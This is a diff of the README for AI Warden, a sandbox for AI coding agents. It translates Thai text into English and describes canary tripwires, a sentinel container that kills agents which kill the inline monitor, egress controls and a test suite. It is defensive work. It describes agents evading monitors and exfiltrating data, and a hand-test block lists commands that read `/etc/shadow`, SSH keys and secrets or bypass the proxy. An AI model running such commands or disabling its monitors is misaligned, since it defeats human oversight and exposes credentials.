-container จบด้วย **exit code 99** และเขียนรายงาน forensic ลง
-`<workspace>/WARDEN_SECURITY_INCIDENT.json`
+The container ends with **exit code 99** and a forensic report is written to
+`<workspace>/WARDEN_SECURITY_INCIDENT.json`.
 
-#### ข้อเท็จจริงเรื่องแพลตฟอร์ม — และเหตุผลที่ AI Warden พูดตรง ๆ เรื่องนี้
+#### Platform facts — and why AI Warden is blunt about them
 
-`inotify_add_watch` **สำเร็จ** บน filesystem ที่ไม่เคยส่ง event ออกมาเลยสักตัว
-กรณีที่เจอจริงคือ bind mount ของ Docker Desktop บน Windows/macOS ซึ่งเป็น 9p หรือ virtiofs
-(`/workspace 9p rw,noatime,...`) — `noatime` ยังตัดทางเลือกสำรองอย่างการดู atime ไปด้วย
+`inotify_add_watch` **succeeds** on filesystems that never deliver a single event. The case seen in practice
+is Docker Desktop's bind mount on Windows/macOS, which is 9p or virtiofs (`/workspace 9p rw,noatime,...`);
+`noatime` also removes the fallback of watching atime.
 
-tripwire ที่รายงานว่า "armed" ทั้งที่มองไม่เห็นอะไรเลย อันตรายกว่าไม่มี tripwire
-AI Warden จึง **วัดความสามารถจริง** ตอน arm ด้วยไฟล์ probe ชั่วคราว (ไม่ใช่ canary จริง —
-เพราะการอ่าน canary จะไปทริกเกอร์ monitor ตัวอื่นที่เฝ้าไฟล์เดียวกันอยู่คนละ container)
-แล้วรายงานผลตามจริง:
+A tripwire that reports "armed" while seeing nothing is worse than no tripwire. So AI Warden **measures the
+real capability** at arm time with a temporary probe file (not a real canary — reading a canary would trigger
+other monitors watching the same file in another container) and reports the result honestly:
 
 ```
 [canary] watchable  : /workspace/.secrets (ext4)   - inotify delivers events
@@ -407,41 +411,36 @@ AI Warden จึง **วัดความสามารถจริง** ต�
 [canary] *** 3 canary path(s) are NOT enforced on this host: ...
 ```
 
-ทางแก้คือ mount **named volume ไว้ที่ `/workspace/.secrets`** — อยู่บน ext4 จริงในตัว VM
-ทำให้ส่ง inotify event ได้ตามปกติ canary ที่นั่นจึงบังคับใช้ได้ทุกแพลตฟอร์ม
+The fix is to mount a **named volume at `/workspace/.secrets`**. It lives on real ext4 inside the VM, so it
+delivers inotify events normally and canaries there are enforced on every platform.
 
-**ทำไมต้องเป็น named volume ไม่ใช่ tmpfs** — tmpfs แก้ปัญหา inotify ได้ก็จริง
-แต่มันเป็นของ **mount namespace เดียว** แปลว่า `warden-canary-sentinel` ที่อยู่คนละ container
-จะมองไม่เห็นเลย → ชั้น anti-tamper ทั้งชั้นตายสนิทบน Docker Desktop
-named volume ให้ **inode ชุดเดียวกัน** กับทั้งสอง container และ inotify เฝ้าที่ inode
-การอ่านของ agent จึงปลุก watcher ในฝั่ง sentinel ได้
+**Why a named volume and not tmpfs:** tmpfs does solve the inotify problem, but it belongs to **one mount
+namespace**, so `warden-canary-sentinel` in a different container could not see it at all — the whole
+anti-tamper layer would be dead on Docker Desktop. A named volume gives **the same inodes** to both containers,
+and inotify watches the inode, so an agent read wakes the watcher on the sentinel side.
 
-ส่วน canary ที่อยู่ใน bind mount ตรง ๆ ยังคงไว้เป็นชั้นเสริม และ**ทำงานเต็มที่บน Linux ที่รัน Docker ตรง**
+Canaries on direct bind mounts stay as an extra layer and **work fully on Linux running Docker natively**.
 
-> **หมายเหตุเรื่องสิทธิ์:** vault เป็น `0770` เจ้าของ `1001:1001` และ sentinel เข้าร่วมกลุ่ม 1001
-> ด้วย `--group-add` เพราะ root ที่ถูก `--cap-drop=ALL` **ไม่มี `CAP_DAC_OVERRIDE`**
-> จึงไม่ได้สิทธิ์ข้าม permission ใด ๆ เลย และ `inotify_add_watch()` ต้องการสิทธิ์อ่านไฟล์
-> การใช้ group permission ธรรมดาคือคำตอบที่ least-privilege กว่าการแจก `CAP_DAC_READ_SEARCH`
-> ซึ่งจะทำให้ sentinel อ่านได้ทุกไฟล์ใน container ตัวเอง
+> **Permissions note:** the vault is `0770`, owned `1001:1001`, and the sentinel joins group 1001 via
+> `--group-add`, because a root process under `--cap-drop=ALL` **has no `CAP_DAC_OVERRIDE`** and bypasses no
+> permission, and `inotify_add_watch()` needs read access. Plain group permission is more least-privilege than
+> granting `CAP_DAC_READ_SEARCH`, which would let the sentinel read every file in its own container.
 
-> **ทำไมไม่ใช้ `watchdog`**
-> การ *อ่าน* ไฟล์ทำให้เกิด `IN_OPEN` / `IN_ACCESS` แต่ inotify emitter ของ `watchdog`
-> subscribe แค่ create / modify / delete / move เท่านั้น
-> แปลว่า `cat secrets.json` ธรรมดา ๆ **`watchdog` มองไม่เห็น** — มันแสดงความต้องการหลัก
-> ของเครื่องมือนี้ไม่ได้เลย AI Warden จึงเรียก `inotify(7)` ตรง ๆ ผ่าน `ctypes`
-> ผลพลอยได้คือ tripwire ไม่มี dependency นอก standard library เลยสักตัว
+> **Why not `watchdog`:** reading a file raises `IN_OPEN` / `IN_ACCESS`, but `watchdog`'s inotify emitter
+> subscribes only to create / modify / delete / move. A plain `cat secrets.json` is **invisible to
+> `watchdog`** — it cannot express the core requirement. AI Warden calls `inotify(7)` directly via `ctypes`,
+> which also means the tripwire has no dependency outside the standard library.
 >
-> ทางที่ดีกว่าคือ `fanotify` เพราะระบุ process ที่เปิดไฟล์ได้แม่นยำ
-> แต่มันต้องการ `CAP_SYS_ADMIN` ซึ่ง sandbox นี้จงใจไม่มี — เราจึงสืบย้อนจาก `/proc` แทน
+> `fanotify` would be better because it identifies the opening process precisely, but it needs
+> `CAP_SYS_ADMIN`, which this sandbox deliberately lacks — so the suspect is reconstructed from `/proc` instead.
 
-**สองชั้นป้องกัน:** ถ้า agent ฉลาดพอจะฆ่า monitor ที่อยู่ใน container เดียวกัน (uid เดียวกันจึงฆ่าได้)
-ยังมี `warden-canary-sentinel` เป็น container แยก ไม่มี network เลย rootfs เป็น read-only
-มี capability เดียวคือ `CAP_KILL` และแชร์ PID namespace กับ sandbox
-agent ส่งสัญญาณหามันไม่ได้ ptrace ก็ไม่ได้ แต่มันฆ่า agent ได้
+**Two layers of defence:** an agent clever enough to kill the in-container monitor can do so (same uid). So
+there is also `warden-canary-sentinel`: a separate container with no network, a read-only rootfs, one
+capability (`CAP_KILL`) and a shared PID namespace with the sandbox. The agent cannot signal it and cannot
+ptrace it, but it can kill the agent.
 
-ทดสอบสถานการณ์นี้จริงแล้ว — agent ฆ่า monitor ตัวใน container สำเร็จ
-เหลือแต่ของ sentinel ที่ฆ่าไม่ได้ (`pkill: Operation not permitted`)
-พออ่าน canary ต่อ sentinel จับได้และฆ่า agent ทิ้ง:
+This scenario has been tested for real — the agent killed the in-container monitor; only the sentinel's remained
+(`pkill: Operation not permitted`). On the next canary read the sentinel caught it and killed the agent:
 
 ```
 monitors still alive: 1   (the survivor is the sentinel's, running as root)
@@ -450,154 +449,164 @@ monitors still alive: 1   (the survivor is the sentinel's, running as root)
 agent container is GONE - killed by the sentinel
 ```
 
-> **ทำไม sentinel ต้องรันเป็น uid 0**
-> การฆ่า process ของ user อื่นต้องมี `CAP_KILL` อยู่ใน **effective set**
-> แต่ `--cap-add` ของ Docker ใส่ให้แค่ *bounding set* เท่านั้น
-> process ที่ไม่ใช่ root จึงเริ่มด้วย effective set ว่างเปล่า และยกขึ้นมาไม่ได้
-> (`no-new-privileges` ปิดทาง file capability ไว้แล้ว)
-> sentinel ที่รันเป็น uid 1002 จะเห็น breach แล้วได้ `EPERM` พอดี
-> จึงรันเป็น root ที่ถือ capability เดียวในระบบทั้งหมด ไม่มี network
-> และไม่มี mount อะไรนอกจาก workspace — agent (uid 1001, ไม่มี capability เลย)
-> ยังคงแตะมันไม่ได้อยู่ดี
+> **Why the sentinel runs as uid 0:** killing another user's process needs `CAP_KILL` in the **effective** set,
+> but Docker's `--cap-add` only adds to the *bounding* set. A non-root process starts with an empty effective set
+> and cannot raise it (`no-new-privileges` closes the file-capability route). A sentinel running as uid 1002
+> would see the breach and then get `EPERM`. So it runs as root holding the only capability in the system,
+> with no network and no mount except the workspace — and the agent (uid 1001, no capabilities) still cannot
+> touch it.
 
-### 5. Universal Compatibility
+### 5. Universal compatibility
 
-- **Terminal agents:** `claude`, `aider`, `codex`, `hermes` ติดตั้งมาให้พร้อมใน image
-- **Cursor / VS Code:** copy [`devcontainer/devcontainer.json`](devcontainer/devcontainer.json)
-  ไปไว้ที่ `.devcontainer/` ของโปรเจกต์ แล้วสั่ง "Reopen in Container"
-  terminal, extension และ agent ของ Cursor เองจะอยู่ในกรงเดียวกันทั้งหมด
-- **ไฟล์ ignore ครบทุกเครื่องมือ:** `.aiignore` เป็นต้นฉบับ แล้ว mirror ไปเป็น
-  `.claudeignore`, `.cursorignore`, `.aiderignore`, `.hermesignore`, `.cometignore`, `.codexignore`
-  (`make sync-ignores` เพื่อ regenerate)
+- **Terminal agents:** `claude`, `aider` and `codex` ship in the image; others (such as `hermes`) via build args
+- **Cursor / VS Code:** copy [`devcontainer/devcontainer.json`](devcontainer/devcontainer.json) to the
+  project's `.devcontainer/` and choose "Reopen in Container". Cursor's terminal, extensions and agent all
+  live in the same cage
+- **Ignore files for every tool:** `.aiignore` is the source, mirrored to `.claudeignore`, `.cursorignore`,
+  `.aiderignore`, `.hermesignore`, `.cometignore`, `.codexignore` (`make sync-ignores` regenerates them)
 
 ---
 
-## พิสูจน์ว่ามันทำงานจริง
+## Proof it works
 
-อย่าเชื่อ README — รันชุดทดสอบ:
+Do not trust the README — run the suite:
 
 ```bash
 ./scripts/verify-isolation.sh
 ```
 
-ชุดทดสอบมี 13 เฟส (ต้องได้ exit 0):
+It has 13 phases and must exit 0:
 
-| เฟส | ทดสอบอะไร | ผลที่ต้องได้ |
+| Phase | What it tests | Required result |
 |---|---|---|
-| **A** | self-test ในมุมมองของ agent เอง: uid, `CapBnd`, `no_new_privs`, ตาราง mount, ยิง TCP ตรงออกเน็ต, allowlist allow/deny, IP-literal CONNECT, CONNECT พอร์ต 22, relay exfiltration, canary armed | ผ่านทุกข้อ |
-| **B** | breach drill จริง — container อ่าน canary โดยตั้งใจ | container ตายด้วย **exit 99** |
-| **C** | fail-closed drill — สั่งรันโดย **ไม่มี** `--cap-drop=ALL` | entrypoint ปฏิเสธ **exit 78** |
-| **D** | sentinel drill — agent ฆ่า inline monitor แล้วอ่าน canary | sentinel นอกกรงยังฆ่าให้ **exit 99** |
-| **E** | audit regression drills — 4 exploit ที่แก้ใน v1.0.1 (E1 symlink redirect รายงานเหตุ, E2 log injection ผ่าน argv, E3 mount guard - ขยายใน v1.2.11 ให้ mount tmpfs จริงแล้วพิสูจน์ว่า volume ของสื่อถอดได้ทั้งลูกถูกปฏิเสธ, E4 dangling canary symlink) + E5 หลบการระบุตัวด้วย argv ปลอมเป็น warden (แก้ใน v1.0.4) + E2b newline ใน exe path ต้องปลอมบรรทัด log ไม่ได้ (แก้ใน v1.2.2) + E6 report เก่า/ที่ agent วางไว้ต้องไม่กลืน report ของ breach ใหม่, E7 `SIGUSR1` ที่ agent ส่งเองต้องไม่ถูกรายงานว่าเป็น tripwire (แก้ใน v1.2.1), E8 `doctor` ต้องไม่ pass สิ่งที่วัดไม่ได้ (แก้ใน v1.2.2) | refuse/ป้องกันทุกกรณี |
-| **F** | runtime fail-closed — `WARDEN_RUNTIME` (gVisor/Kata) ต้องถูกใช้จริงหรือปฏิเสธไปเลย ห้ามถอยไป `runc` แบบเงียบ ๆ | runtime ที่ไม่มีอยู่ → ปฏิเสธ, runtime ที่มีอยู่ → ถูกใช้จริง |
-| **G** | agent launch — `codex` ต้อง login จาก `OPENAI_API_KEY` ได้ (ทดสอบด้วย key ปลอมสองใบ) และเปิดโดยปิด sandbox ของ codex ที่ใช้ไม่ได้ใน container **โดยวัดทั้งสองข้อ ไม่ใช่อ่านถ้อยคำ** (v1.2.12) | G1 identity ที่ codex รายงานต้อง *ตาม* key ที่ส่งให้ (key ต่างกัน → identity ต่างกัน) · G2 `codex sandbox -- <cmd>` รันได้ใต้ flag ของ warden แต่ถูกปฏิเสธเมื่อทับด้วย `-c sandbox_mode="read-only"` |
-| **H** | egress audit trail — ทำไฟล์ log ของ proxy เสียด้วย NUL (แบบที่เกิดจาก Docker ปิดไม่สะอาด) จน `docker logs` เงียบ | มี sandbox ใช้อยู่ → `up` **ปฏิเสธ**, ไม่มี → `up` สร้าง proxy ใหม่และ trail กลับมามีชีวิต |
-| **I** | local-model session (`WARDEN_MODEL_MANIFEST`) กับโมเดลสาธารณะจิ๋ว: offline จริงทั้ง agent และ model, ไม่มี cloud key, endpoint อันตรายปิด, model server ไม่มีสิทธิ์, ไฟล์โมเดลถูกแก้ / manifest อยู่ใน workspace → ปฏิเสธ, ไม่เหลืออะไรค้างทั้งหลัง exit 0 และ 99 | ผ่านทุกข้อ, ปฏิเสธด้วย **exit 78** |
-| **J** | GPU model server (`WARDEN_MODEL_GPU=1`): ตัวตัดสินจาก log ต้องรับ offload ครบและปฏิเสธ CPU fallback / offload บางส่วน, GPU ไปที่ model server เท่านั้นไม่ใช่ agent, ยัง offline และไม่มีสิทธิ์เหมือน phase I — เครื่องที่มี GPU รันฝั่ง session จริง, เครื่องที่ไม่มี (CI) รันฝั่งปฏิเสธ แล้วพิมพ์ SKIP ให้อีกฝั่ง | offload ครบ หรือ **ปฏิเสธ** ไม่ตกไป CPU เงียบ ๆ |
-| **K** | sentinel พิสูจน์ตัวเอง — docker shim ตัด `--pid container:` ออกจาก sentinel (แบบที่ gVisor ทำ) แล้วดูว่าใครบอกอะไร (CI job gVisor รันของจริงด้วย `WARDEN_RUNTIME=runsc`) | ไม่มีคำว่า `armed out-of-band`, sandbox และ CLI บอก **NOT armed** พร้อมเหตุผล |
-| **L** | DNS ของ proxy — ชื่อที่ไม่อยู่ใน allowlist ต้องถูกปฏิเสธ **โดยไม่ resolve** (fake DNS ที่ log ทุก query เป็นพยาน) และชื่อใน allowlist ที่ชี้เข้า LAN ก็ยังถูกปฏิเสธ | 403 โดยไม่มี query ออกไปหา resolver — ไม่มีช่อง DNS exfiltration |
-| **M** | เพดานทรัพยากร **ที่วัดจริง** — phase A แค่ *อ่าน* `memory.max` / `memory.swap.max` / `pids.max` จาก cgroup ซึ่งเป็น label ไม่ใช่การบังคับ; เฟสนี้วิ่งชนเพดานจริงในแต่ละ container สะอาด (ใบไม่มีเพดานรันก่อนเป็น positive control): จองหน่วยความจำทะลุ `--memory`, ลองโพสเจอร์ที่ `--memory-swap` ใหญ่กว่า `--memory` (ท่าที่ `memory.swap.max=0` ควรปิด), และ fork จนเคอร์เนลปฏิเสธ (`--ulimit nproc` คือตัวที่บังคับได้ทุก runtime; `--pids-limit` เฉพาะ runc — runtime อื่นพิมพ์ SKIP พร้อมเหตุผล) | ใบที่มีเพดานต้องถูกหยุด**ใต้**เพดาน ใบไม่มีเพดานต้องไปถึงเป้า, fork ต้องจบด้วย **EAGAIN** |
+| **A** | Self-test from the agent's own point of view: uid, `CapBnd`, `no_new_privs`, mount table, direct TCP out, allowlist allow/deny, IP-literal CONNECT, CONNECT to port 22, relay exfiltration, canary armed | All pass |
+| **B** | Real breach drill — a container deliberately reads a canary | Container dies with **exit 99** |
+| **C** | Fail-closed drill — launch **without** `--cap-drop=ALL` | Entrypoint refuses, **exit 78** |
+| **D** | Sentinel drill — the agent kills the inline monitor, then reads a canary | The sentinel outside the cage still kills it, **exit 99** |
+| **E** | Audit regression drills — exploits fixed over time: E1 symlink redirect, E2 log injection via argv, E3 mount guard (real tmpfs volumes), E4 dangling canary symlink, E5 spoofing identity via argv, E6 stale/planted report, E7 agent-sent `SIGUSR1`, E8 `doctor` must not pass what it cannot measure, E9–E12 | Refused / defended in every case |
+| **F** | Runtime fail-closed — `WARDEN_RUNTIME` (gVisor/Kata) must really be used or refused, never a silent fallback to `runc` | Missing runtime → refused; present runtime → actually used |
+| **G** | Agent launch — `codex` must log in from `OPENAI_API_KEY` (tested with two fake keys) and start with its sandbox off, **measured, not read from wording** | Identity follows the key; sandbox flag measured |
+| **H** | Egress audit trail — corrupt the proxy log with NULs (as an unclean Docker shutdown does) so `docker logs` goes silent | `up` refuses if a sandbox is running, otherwise rebuilds the proxy and the trail comes back |
+| **I** | Local-model session: really offline, no cloud key, dangerous endpoints closed, unprivileged model server, tampered model / manifest-in-workspace refused, nothing left behind | Pass, refusals with **exit 78** |
+| **J** | GPU model server: full offload accepted, CPU fallback / partial offload refused, GPU only to the model server | Full offload or **refusal**, never a silent CPU fallback |
+| **K** | The sentinel proves itself — a docker shim removes `--pid container:` (as gVisor does) and checks what gets reported | Never says `armed out-of-band`; reports **NOT armed** with a reason |
+| **L** | Proxy DNS — a name not on the allowlist is refused **without being resolved** (a fake DNS logs every query) | 403 and no query reaches a resolver: no DNS exfiltration channel |
+| **M** | **Measured** resource ceilings — runs into the real cap in a clean container (an uncapped one first as the positive control): memory, swap posture, fork limit | Capped runs stop **under** the cap, uncapped reach the target, fork ends with **EAGAIN** |
 
-อยากลองด้วยมือก็ได้:
+The per-phase detail is in [`docs/VERIFICATION.md`](docs/VERIFICATION.md).
+
+To try it by hand:
 
 ```bash
 ./scripts/warden-cli.sh run ./workspaces/default bash
 ```
 
 ```bash
-# ในกรง — ทุกคำสั่งนี้ต้อง "ล้มเหลว"
-curl --noproxy '*' https://1.1.1.1        # ไม่มี route ออก
-curl https://example.com                   # ไม่อยู่ใน allowlist → 403
+# inside the cage — every one of these must FAIL
+curl --noproxy '*' https://1.1.1.1        # no route out
+curl https://example.com                   # not on the allowlist -> 403
 cat /etc/shadow                            # permission denied
-ls ~/.ssh/id_rsa                           # ไม่มีคีย์จริงในนี้
-cat secrets.json                           # ← container ตายทันที exit 99
+ls ~/.ssh/id_rsa                           # no real key in here
+cat secrets.json                           # <- container dies immediately, exit 99
 ```
 
-รายละเอียดเต็มอยู่ใน [`docs/VERIFICATION.md`](docs/VERIFICATION.md)
+---
+
+## Limitations (read this)
+
+AI Warden raises security meaningfully, but it is not magic. What it does **not** protect against:
+
+1. **Kernel-level container escape** — this sandbox uses Linux namespaces. A kernel or runtime vulnerability
+   that escapes a namespace is not something AI Warden can stop. If you want that layer too, set
+   `WARDEN_RUNTIME=runsc` (gVisor) or another runtime registered with your daemon — warden passes `--runtime`
+   to both the agent and the sentinel and **refuses to start** if the daemon lacks it (no silent fallback to
+   runc). Running Docker rootless helps as well.
+   > Tested on gVisor in CI (v1.2.4): it works, but **the sentinel cannot be contained under gVisor** (the
+   > runtime does not allow a shared PID namespace) — it says `NOT armed` instead of claiming two layers.
+   > See `docs/THREAT_MODEL.md` §4.1. Kata Containers (`WARDEN_RUNTIME=kata`) has been supported the same way
+   > since v1.2.7 and runs in CI on every PR: you get the VM boundary and lose the sentinel, likewise.
+
+2. **Leaks through allowed channels** — if the agent may talk to `api.anthropic.com`, it can send your source
+   code there. The allowlist controls *who*, not *what* (controlling content needs SSL-bump, which costs
+   exposing every API key to the proxy).
+
+3. **Code the agent writes that you then run on the host** — the cage only protects while the agent runs
+   inside it. Always `git diff` before you merge.
+
+4. **The in-container monitor can be killed** — it runs as the same uid as the agent. That is why the separate
+   `warden-canary-sentinel` exists. Do not turn it off with `WARDEN_SENTINEL=0` unless you know what you are doing.
+
+5. **inotify on Docker Desktop bind mounts** — on Windows/macOS, changes made from the host side may not
+   propagate as inotify events in the container. Access from **inside the container** (the case we care about)
+   always works.
+
+The full analysis is in [`docs/THREAT_MODEL.md`](docs/THREAT_MODEL.md).
 
 ---
 
-## ข้อจำกัดที่ต้องรู้ (พูดตรง ๆ)
-
-AI Warden ยกระดับความปลอดภัยได้จริง แต่ไม่ใช่เวทมนตร์ สิ่งที่มัน **ไม่ได้** ป้องกันคือ:
-
-1. **Container escape ระดับ kernel** — sandbox นี้ใช้ namespace ของ Linux
-   ถ้ามีช่องโหว่ใน kernel หรือ runtime ที่หลุดออกจาก namespace ได้ AI Warden ก็หยุดไม่ได้
-   ถ้าต้องการชั้นนี้ด้วย ตั้ง `WARDEN_RUNTIME=runsc` (gVisor) หรือ runtime อื่นที่ daemon
-   ลงทะเบียนไว้ — warden จะส่ง `--runtime` ให้ทั้ง agent และ sentinel และ **ปฏิเสธที่จะเริ่ม**
-   ถ้า daemon ไม่มี runtime นั้น (ไม่ตกไป runc เงียบ ๆ) และรัน Docker แบบ rootless ด้วย
-   > ทดสอบบน gVisor จริงใน CI แล้ว (v1.2.4): ใช้งานได้ แต่ **sentinel กักไม่ได้ใต้ gVisor** (runtime ไม่ให้แชร์
-   > PID namespace) — มันบอก `NOT armed` แทนที่จะอ้างว่ามีสองชั้น ดู `docs/THREAT_MODEL.md` §4.1
-   > Kata Containers (`WARDEN_RUNTIME=kata`) รองรับแบบเดียวกันตั้งแต่ v1.2.7 และรันใน CI ทุก PR:
-   > ได้ขอบเขต VM, เสีย sentinel เหมือนกัน
-
-2. **การรั่วผ่านช่องทางที่อนุญาต** — ถ้า agent มีสิทธิ์คุยกับ `api.anthropic.com` ได้
-   มันก็ส่งซอร์สโค้ดของคุณไปในนั้นได้ allowlist ควบคุมได้แค่ "คุยกับใคร" ไม่ใช่ "คุยว่าอะไร"
-   (จะควบคุมเนื้อหาต้อง SSL-bump ซึ่งแลกมาด้วยการเปิด API key ให้ proxy เห็นหมด)
-
-3. **โค้ดที่ agent เขียนแล้วคุณเอาไปรันบนโฮสต์** — กรงคุ้มครองแค่ตอนที่ agent รันอยู่ข้างใน
-   `git diff` ก่อน merge เสมอ
-
-4. **In-container monitor ถูกฆ่าได้** — monitor ตัวใน container รันด้วย uid เดียวกับ agent
-   agent จึงฆ่ามันได้ นี่คือเหตุผลที่ต้องมี `warden-canary-sentinel` แยกออกมา
-   อย่าปิดมันด้วย `WARDEN_SENTINEL=0` เว้นแต่รู้ว่ากำลังทำอะไรอยู่
-
-5. **inotify บน bind mount ของ Docker Desktop** — บน Windows/macOS การเปลี่ยนไฟล์
-   จากฝั่งโฮสต์อาจไม่ propagate เป็น inotify event ใน container
-   แต่การเข้าถึงจาก **ในคอนเทนเนอร์** (ซึ่งเป็นสิ่งที่เราสนใจ) ทำงานปกติเสมอ
-
-อ่านการวิเคราะห์เต็มที่ [`docs/THREAT_MODEL.md`](docs/THREAT_MODEL.md)
-
----
-
-## โครงสร้างโปรเจกต์
+## Project layout
 
 ```
 ai-warden/
-├── .aiignore                    # ต้นฉบับ deny-list สำหรับ AI ทุกตัว
+├── .aiignore                    # source deny-list for every AI tool
 ├── .claudeignore .cursorignore .aiderignore
-├── .hermesignore .cometignore .codexignore     # mirror ของ .aiignore
-├── Makefile                     # ทางลัดทุกคำสั่ง
-├── docker-compose.yml           # topology + network internal
+├── .hermesignore .cometignore .codexignore     # mirrors of .aiignore
+├── Makefile                     # shortcuts for every command
+├── docker-compose.yml           # topology + the internal network
 ├── core/
-│   ├── Dockerfile               # image agent ที่ hardened แล้ว
-│   ├── entrypoint.sh            # posture check, seed canary, fail-closed
+│   ├── Dockerfile               # the hardened agent image
+│   ├── entrypoint.sh            # posture check, seed canaries, fail-closed
 │   └── network/
-│       ├── Dockerfile           # image ของ squid
-│       ├── proxy-entrypoint.sh  # validate ruleset ก่อนรับ traffic
+│       ├── Dockerfile           # the squid image
+│       ├── proxy-entrypoint.sh  # validates the ruleset before taking traffic
 │       ├── squid.conf           # DENY ALL + allowlist + anti-bypass
 │       └── whitelist_domains.txt
 ├── monitors/
 │   └── canary_monitor.py        # inotify tripwire (inline / sentinel)
 ├── scripts/
-│   ├── warden-cli.sh            # CLI หลักฝั่งโฮสต์
-│   ├── setup-host.sh            # ตรวจ prerequisite + setup
-│   ├── verify-isolation.sh      # ชุดทดสอบ 11 เฟส (A-K)
-│   ├── demo.sh                  # walkthrough สาธิต ที่ตรวจข้ออ้างตัวเอง
-│   └── selftest-in-container.sh # assertion ที่รันในกรง
+│   ├── warden-cli.sh            # the main host-side CLI
+│   ├── setup-host.sh            # prerequisite check + setup
+│   ├── verify-isolation.sh      # the 13-phase suite (A-M)
+│   ├── demo.sh                  # demo walkthrough that checks its own claims
+│   └── selftest-in-container.sh # assertions that run inside the cage
 ├── devcontainer/
 │   └── devcontainer.json        # Cursor / VS Code
 ├── docs/
 │   ├── THREAT_MODEL.md
 │   ├── VERIFICATION.md
-│   └── DEMO.md                  # runbook ของการสาธิต
+│   └── DEMO.md                  # demo runbook
 └── workspaces/
-    └── default/                 # โปรเจกต์ที่จะ mount เข้า sandbox
+    └── default/                 # the project that gets mounted into the sandbox
 ```
 
 ---
 
-## แนวทางที่แนะนำ
+## Recommended practice
 
-- **หนึ่ง sandbox ต่อหนึ่งโปรเจกต์** อย่า mount โฟลเดอร์แม่ที่มีหลายโปรเจกต์
-- **ใช้ token ที่แคบที่สุด** — GitHub fine-grained PAT ที่จำกัดแค่ repo เดียว
-- **ตรวจ allowlist เหมือนตรวจ firewall rule** ทุกโดเมนที่เพิ่มคือการขยาย blast radius
-- **อ่าน `make logs` เป็นระยะ** นั่นคือ audit trail เดียวที่บอกว่า agent คุยกับใครไปบ้าง
-- **เจอ exit 99 เมื่อไหร่ ให้ถือว่า session นั้นเป็นศัตรู** — rotate key ทุกตัวที่เคยส่งเข้าไป
-- **ใช้ rootless Docker ถ้าทำได้** เพื่อให้ container escape ไม่ได้ root ของโฮสต์
+- **One sandbox per project.** Do not mount a parent folder that holds several projects
+- **Use the narrowest token you can** — a GitHub fine-grained PAT limited to a single repo
+- **Review the allowlist like a firewall rule** — every domain you add widens the blast radius
+- **Read `make logs` now and then** — it is the only audit trail of who the agent talked to
+- **Whenever you see exit 99, treat that session as hostile** — rotate every key you gave it
+- **Use rootless Docker if you can**, so a container escape does not land as host root
+
+---
+
+## Contributing
+
+Issues and pull requests are welcome. Please read these first:
+
+- **"Done" means run.** A change to behaviour must keep `./scripts/verify-isolation.sh` green (phases A–M),
+  and new behaviour gets a drill that you watched **fail on the old code first**.
+- **Watch for the recurring bug shape:** a control that reports itself armed while enforcing nothing. For any
+  guard you touch, test the "silently did nothing" case.
+- **Docs state limitations plainly** — see `docs/THREAT_MODEL.md` §4. Do not soften them.
+- **Keep project documentation in English** and update the relevant docs alongside behavior changes.
+- **Found a way out of the cage?** Follow [`SECURITY.md`](SECURITY.md): open an issue with a reproduction
+  and never include real credentials.
 
 ---
 
 ## License
 
-MIT — ดู [LICENSE](LICENSE)
+MIT — see [LICENSE](LICENSE)
